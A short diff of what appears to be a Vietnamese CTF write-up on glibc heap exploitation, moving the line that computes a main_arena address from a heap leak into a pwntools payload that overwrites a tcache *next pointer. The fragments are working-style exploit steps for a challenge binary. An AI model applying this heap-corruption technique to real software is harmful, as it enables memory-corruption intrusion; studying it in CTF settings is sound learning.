@@ -109,10 +109,6 @@ Khi free 7 chunk đầu thì chúng sẽ được đưa vào tcache bins. Và t�
 
 - Script:
 
-.
-
-        main_arena=heap_leak+0x360
-
 Tạo thêm 7 chunk (thêm 2 chunk đầu) để có 9 chunk. Chunk cuối để ghi đè *next và chặn Top Chunk Consolidation
 
         for i in range(7):    
@@ -138,7 +134,8 @@ Truy cập chunk thứ 9 để ghi đè con trỏ `*next` thành nơi chứa `ma
         p.sendlineafter(b'choice:',b'2')
         p.sendlineafter(b'username:',b'8')
         p.sendlineafter(b'password:',b'1')
-        
+
+        main_arena=heap_leak+0x360
         payload=b'A'*8
         payload+=p64(main_arena-0x78)
         p.sendlineafter(b'choice:',b'3')
